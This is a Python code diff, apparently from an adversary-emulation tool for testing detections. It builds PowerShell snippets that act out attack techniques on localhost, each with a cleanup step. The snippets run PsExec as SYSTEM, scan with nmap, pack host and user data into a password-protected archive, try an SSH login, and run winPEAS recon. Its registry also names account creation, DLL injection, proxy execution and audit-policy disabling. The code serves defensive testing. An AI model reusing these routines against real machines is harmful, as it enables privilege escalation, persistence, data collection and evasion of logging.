+        "$bat = " + _q(bat) + "\n"
+        "$marker = " + _q(marker) + "\n"
+        "$r = [ordered]@{ technique = 'psexec_local'; exe = $exe; bat = $bat }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $bat) | Out-Null\n"
+        "if (Test-Path $marker) { Remove-Item -Force $marker -ErrorAction SilentlyContinue }\n"
+        "$body = \"@echo off`r`necho psexec-" + tag + ">\" + $marker + \"`r`n\"\n"
+        "Set-Content -Path $bat -Value $body -Encoding ASCII\n"
+        "try {\n"
+        "  & $exe -accepteula -nobanner -s '\\\\127.0.0.1' cmd.exe /c $bat 2>&1 | Out-Null\n"
+        "  $r.rc = $LASTEXITCODE; $r.executed = $true\n"
+        "} catch { $r.executed = $false; $r.exec_error = $_.Exception.Message }\n"
+        "Start-Sleep -Seconds 4\n"
+        "$r.marker_created = Test-Path $marker\n"
+        "if ($r.marker_created) { $r.result = 'PsExec ran the command as SYSTEM over the local admin share' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _psexec_cleanup(params):
+    files = ",".join(_q(f) for f in (_p(params["tag"], "psexec.cmd"),
+                                     _p(params["tag"], "psexec.marker")))
+    return (
+        "& sc.exe delete PSEXESVC 2>&1 | Out-Null\n"
+        "foreach ($p in @(" + files + ")) { if (Test-Path $p) { "
+        "Remove-Item -Force $p -ErrorAction SilentlyContinue } }\n"
+        "@{ removed = $true } | ConvertTo-Json -Compress\n"
+    )
+
+
+def _nmap_scan_execute(params):
+    tag = params["tag"]
+    out = _p(tag, "nmap.txt")
+    return (
+        _h() +
+        _tool_guard(NMAP) +
+        "$out = " + _q(out) + "\n"
+        "$r = [ordered]@{ technique = 'nmap_scan'; out = $out; exe = $exe }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $out) | Out-Null\n"
+        "try {\n"
+        "  & $exe -Pn -sT -p 445,3389,5985,47001 --host-timeout 60s -oN $out 127.0.0.1 2>&1 | Out-Null\n"
+        "  $r.rc = $LASTEXITCODE; $r.executed = $true\n"
+        "} catch { $r.executed = $false; $r.exec_error = $_.Exception.Message }\n"
+        "$r.report = (Test-Path $out) -and "
+        "((Get-Content $out -Raw -ErrorAction SilentlyContinue) -match 'Nmap scan report')\n"
+        "if ($r.report) { $r.result = 'nmap connect scan of localhost completed' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _nmap_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "nmap.txt")])(params)
+
+
+def _archive_collected_execute(params):
+    tag = params["tag"]
+    d, arc = _p(tag, "collect"), _p(tag, "collected.7z")
+    return (
+        _h() +
+        _tool_guard(SEVENZR) +
+        "$dir = " + _q(d) + "\n"
+        "$arc = " + _q(arc) + "\n"
+        "$pw = " + _q(f"Logsim!{tag}") + "\n"
+        "$r = [ordered]@{ technique = 'archive_collected'; archive = $arc; exe = $exe }\n"
+        "New-Item -ItemType Directory -Force -Path $dir | Out-Null\n"
+        "Set-Content -Path (Join-Path $dir 'host.txt') -Value ($env:COMPUTERNAME + ' ' + $env:USERNAME) -Encoding ASCII\n"
+        "Set-Content -Path (Join-Path $dir 'net.txt') -Value ((ipconfig /all | Out-String)) -Encoding ASCII\n"
+        "Set-Content -Path (Join-Path $dir 'names.txt') -Value "
+        "((Get-LocalUser -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Name) -join \"`n\") -Encoding ASCII\n"
+        "if (Test-Path $arc) { Remove-Item -Force $arc -ErrorAction SilentlyContinue }\n"
+        "try {\n"
+        "  & $exe a -t7z ('-p' + $pw) $arc (Join-Path $dir '*') 2>&1 | Out-Null\n"
+        "  $r.rc = $LASTEXITCODE; $r.created = (Test-Path $arc)\n"
+        "} catch { $r.created = $false; $r.exec_error = $_.Exception.Message }\n"
+        "if ($r.created) { $r.bytes = (Get-Item $arc).Length; $r.result = 'collected host data archived with a password' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _archive_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "collected.7z"),
+                                  _p(p["tag"], "collect")])(params)
+
+
+def _plink_auth_execute(params):
+    return (
+        _h() +
+        _tool_guard(PLINK) +
+        "$r = [ordered]@{ technique = 'plink_auth'; target = '127.0.0.1:22'; exe = $exe }\n"
+        "try {\n"
+        "  $o = & $exe -batch -no-antispoof -P 22 -l logsim -pw 'Logsim!bad1' 127.0.0.1 exit 2>&1 | Out-String\n"
+        "  $r.rc = $LASTEXITCODE; $r.executed = $true\n"
+        "  $r.output = ($o.Trim() -split \"`r?`n\" | Select-Object -First 3) -join ' | '\n"
+        "} catch { $r.executed = $false; $r.exec_error = $_.Exception.Message }\n"
+        "if ($r.executed) { $r.result = 'plink attempted an SSH login to localhost' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _winpeas_recon_execute(params):
+    tag = params["tag"]
+    out, errf = _p(tag, "winpeas.txt"), _p(tag, "winpeas.err")
+    return (
+        _h() +
+        _tool_guard(WINPEAS) +
+        "$out = " + _q(out) + "\n"
+        "$errf = " + _q(errf) + "\n"
+        "$r = [ordered]@{ technique = 'winpeas_recon'; out = $out; exe = $exe }\n"
+        "try {\n"
+        "  $p = Start-Process -FilePath $exe -ArgumentList 'systeminfo' -PassThru "
+        "-WindowStyle Hidden -RedirectStandardOutput $out -RedirectStandardError $errf -ErrorAction Stop\n"
+        "  $r.started = $true\n"
+        "  try { Wait-Process -Id $p.Id -Timeout 90 -ErrorAction Stop } "
+        "catch { if (-not $p.HasExited) { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue; "
+        "$r.timed_out = $true } }\n"
+        "} catch { $r.started = $false; $r.exec_error = $_.Exception.Message }\n"
+        "$r.output_bytes = 0\n"
+        "if (Test-Path $out) { $r.output_bytes = (Get-Item $out).Length }\n"
+        "if ($r.output_bytes -gt 0) { $r.result = ('winPEAS wrote ' + $r.output_bytes + ' bytes of host recon') }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _winpeas_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "winpeas.txt"),
+                                  _p(p["tag"], "winpeas.err")])(params)
+
+
+# ── Registration ──────────────────────────────────────────────────────────────
+
+ACTIVITY_PAYLOADS.update({
+    # Tranche 2 -- detection-class coverage
+    "wmic_process_create": {
+        "description": "wmic process call create runs a batch child (T1047)",
+        "execute": _wmic_process_create_execute, "cleanup": _wmic_process_create_cleanup,
+        "judge": _judge("WMIC process create"), "needs": ("tag",)},
+    "schtasks_persist": {
+        "description": "schtasks /create onlogon as SYSTEM with a batch action, then /run (T1053.005)",
+        "execute": _schtasks_persist_execute, "cleanup": _schtasks_persist_cleanup,
+        "judge": _judge("scheduled task"), "needs": ("tag",)},
+    "local_account_add": {
+        "description": "net user /add a local account and add it to Administrators (T1136.001)",
+        "execute": _local_account_add_execute, "cleanup": _local_account_add_cleanup,
+        "judge": _judge("local account creation"), "needs": ("tag",)},
+    "mavinject_inject": {
+        "description": "Mavinject.exe <pid> /INJECTRUNNING version.dll into notepad (T1218.013)",
+        "execute": _mavinject_inject_execute, "cleanup": _mavinject_cleanup,
+        "judge": _judge("Mavinject injection"), "needs": ("tag",)},
+    "installutil_proxy": {
+        "description": "csc builds a RunInstaller class, InstallUtil executes its Install method (T1218.004)",
+        "execute": _installutil_proxy_execute, "cleanup": _installutil_cleanup,
+        "judge": _judge("InstallUtil proxy execution"), "needs": ("tag",)},
+    "regasm_proxy": {
+        "description": "csc builds a COM-visible assembly, RegAsm invokes its ComRegisterFunction (T1218.009)",
+        "execute": _regasm_proxy_execute, "cleanup": _regasm_cleanup,
+        "judge": _judge("RegAsm proxy execution"), "needs": ("tag",)},
+    "silent_process_exit": {
+        "description": "IFEO SilentProcessExit MonitorProcess + GlobalFlag 0x200 on notepad (T1546.012)",
+        "execute": _silent_process_exit_execute, "cleanup": _silent_process_exit_cleanup,
+        "judge": _judge("SilentProcessExit monitor"), "needs": ("tag",)},
+    "masquerade_copy": {
+        "description": "copy cmd.exe to a suspicious name (svchost.exe) and run it (T1036.005)",
+        "execute": _masquerade_copy_execute, "cleanup": _masquerade_cleanup,
+        "judge": _judge("masquerading copy"), "needs": ("tag",)},
+    "bits_job": {
+        "description": "bitsadmin job with a notify command line, then cancelled (T1197)",
+        "execute": _bits_job_execute, "cleanup": _bits_cleanup,
+        "judge": _judge("BITS job"), "needs": ("tag",)},
+    "eicar_drop": {
+        "description": "write the inert EICAR test string for the file-reputation engine (T1204.002)",
+        "execute": _eicar_drop_execute, "cleanup": _eicar_cleanup,
+        "judge": _judge("EICAR drop"), "needs": ("tag",)},
+    "certutil_urlcache": {
+        "description": "certutil -urlcache -f downloads a file (ingress tool transfer, T1105)",
+        "execute": _certutil_urlcache_execute, "cleanup": _urlcache_cleanup,
+        "judge": _judge("certutil download"), "needs": ("tag",)},
+    "pktmon_capture": {
+        "description": "pktmon filter + start --capture for 6 s on TCP/445, then stop (T1040)",
+        "execute": _pktmon_capture_execute, "cleanup": _pktmon_cleanup,
+        "judge": _judge("pktmon capture"), "needs": ("tag",)},
+    "bcdedit_recovery": {
+        "description": "bcdedit disables recovery, then re-enables it (T1490, reverted)",
+        "execute": _bcdedit_recovery_execute, "cleanup": _noop_cleanup,
+        "judge": _judge("bcdedit recovery disable"), "needs": ()},
+    "auditpol_disable": {
+        "description": "auditpol disables Logon auditing, then restores success+failure (T1562.002, reverted)",
+        "execute": _auditpol_disable_execute, "cleanup": _noop_cleanup,
+        "judge": _judge("audit policy disable"), "needs": ()},
+
+    # Tranche 3 -- staged hacktools
+    "psexec_local": {
+        "description": "PsExec64 -s \\\\127.0.0.1 runs a child as SYSTEM over the admin share (T1569.002)",
+        "execute": _psexec_local_execute, "cleanup": _psexec_cleanup,
+        "judge": _tool_judge("PsExec", "PsExec64.exe"), "needs": ("tag",)},
+    "nmap_scan": {
+        "description": "staged nmap connect-scans localhost 445/3389/5985/47001 (T1046)",
+        "execute": _nmap_scan_execute, "cleanup": _nmap_cleanup,
+        "judge": _tool_judge("nmap scan", "nmap.exe"), "needs": ("tag",)},
+    "archive_collected": {
+        "description": "stage host files with 7zr into a password-protected archive (T1560.001)",
+        "execute": _archive_collected_execute, "cleanup": _archive_cleanup,
+        "judge": _tool_judge("7z archive", "7zr.exe"), "needs": ("tag",)},
+    "plink_auth": {
+        "description": "staged plink attempts a batch SSH login to localhost (T1021.004)",
+        "execute": _plink_auth_execute, "cleanup": _noop_cleanup,
+        "judge": _tool_judge("plink SSH attempt", "plink.exe"), "needs": ("tag",)},
+    "winpeas_recon": {
+        "description": "staged winPEAS runs its systeminfo checks, output deleted in cleanup (T1082)",
+        "execute": _winpeas_recon_execute, "cleanup": _winpeas_cleanup,
+        "judge": _tool_judge("winPEAS recon", "winPEASx64.exe"), "needs": ("tag",)},
+})
